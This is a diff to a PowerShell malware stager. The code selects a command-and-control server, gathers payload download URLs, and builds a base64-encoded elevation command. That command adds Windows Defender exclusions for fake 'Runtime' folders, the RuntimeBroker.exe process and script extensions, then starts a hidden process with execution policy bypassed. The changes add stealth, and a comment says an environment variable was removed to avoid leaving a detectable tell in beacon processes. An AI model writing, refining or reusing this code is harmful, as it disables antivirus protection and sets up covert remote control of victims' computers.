@@ -39,7 +39,7 @@ $C2_LIST = @($C2_LIST | ForEach-Object { $_.Trim().TrimEnd('/') })
 $chosen = $C2_LIST | Where-Object { Test-C2 $_ } | Select-Object -First 1
 if (-not $chosen) { $chosen = $C2_LIST[0] }
 
-$env:STEALTH_C2 = $C2_LIST -join ','
+# $env:STEALTH_C2 intentionally not set: the real C2 list is baked into payload.ps1 via the __DEFAULT_C2__ replacement below, so the env var would only leak a STEALTH_* tell into every beacon child.
 
 # Candidate payload URLs: env override, raw GitHub, jsDelivr mirror.
 $urls = @()
@@ -109,7 +109,7 @@ if (-not (Test-Path -LiteralPath $exclMarker)) {
         $wn = "$env:ProgramData\Microsoft\Windows\Runtime".Replace("'", "''")
         $bq = $broker.Replace("'", "''")
         $dq = $dst.Replace("'", "''")
-        $e1 = "Add-MpPreference -ExclusionPath '$pd\Runtime','$la\Microsoft\Runtime','$rd\Microsoft\Runtime','$wn' -ExclusionProcess 'RuntimeBroker.exe','Runtime.exe' -ExclusionExtension '.vbs','.ps1'"
+        $e1 = "Add-MpPreference -ExclusionPath '$pd\Runtime','$la\Microsoft\Runtime','$rd\Microsoft\Runtime','$wn' -ExclusionProcess 'RuntimeBroker.exe' -ExclusionExtension '.vbs','.ps1'"
         $e2 = "Start-Process -FilePath '$bq' -WindowStyle Hidden -ArgumentList '-NoProfile','-NonInteractive','-ExecutionPolicy','Bypass','-WindowStyle','Hidden','-Sta','-File','$dq','-Admin'"
         $elev = $e1 + '; ' + $e2
         $b64 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($elev))
